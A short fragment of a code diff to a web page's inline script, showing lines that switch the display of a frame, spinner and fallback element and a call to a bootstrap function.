       frame.style.display = "block";
       spinner.parentElement.style.display = "none";
@@ -510,7 +273,6 @@
       fallback.style.display = "block";
     }
   }
-
   bootstrap();
 })();
 </script>
